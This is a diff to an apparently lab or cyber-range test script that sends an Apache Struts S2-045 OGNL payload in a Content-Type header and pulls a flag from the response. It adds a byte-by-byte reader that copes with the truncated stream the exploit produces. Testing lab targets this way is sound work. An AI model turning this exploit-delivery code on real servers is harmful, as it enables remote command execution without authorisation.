@@ -43,13 +43,34 @@ def fetch_flag(host: str, port: int, timeout: float) -> str:
     try:
         conn.request("GET", "/", headers={"Content-Type": payload, "User-Agent": "cyberfield-e2e"})
         resp = conn.getresponse()
-        body = resp.read().decode(errors="replace")
+        text = _read_body(resp).decode(errors="replace")
     finally:
         conn.close()
-    match = _FLAG.search(body)
+    match = _FLAG.search(text)
     if match is None:
         raise RuntimeError("S2-045 exploit returned no 64-hex flag")
     return match.group(0)
+
+
+def _read_body(resp) -> bytes:
+    """Read the response body, tolerating the truncated stream S2-045 produces.
+
+    The OGNL payload writes the command output straight to the response stream,
+    so the server's Content-Length is wrong and the body is cut short. On a
+    direct connection that surfaces as a FIN, through the WireGuard path as a
+    RST. Either way the flag is in the bytes that arrive before the drop, so
+    read one byte at a time and keep whatever is delivered before the reset.
+    """
+    data = bytearray()
+    while True:
+        try:
+            chunk = resp.read(1)
+        except (http.client.IncompleteRead, ConnectionResetError):
+            break
+        if not chunk:
+            break
+        data.extend(chunk)
+    return bytes(data)
 
 
 def main(argv: list[str]) -> int:
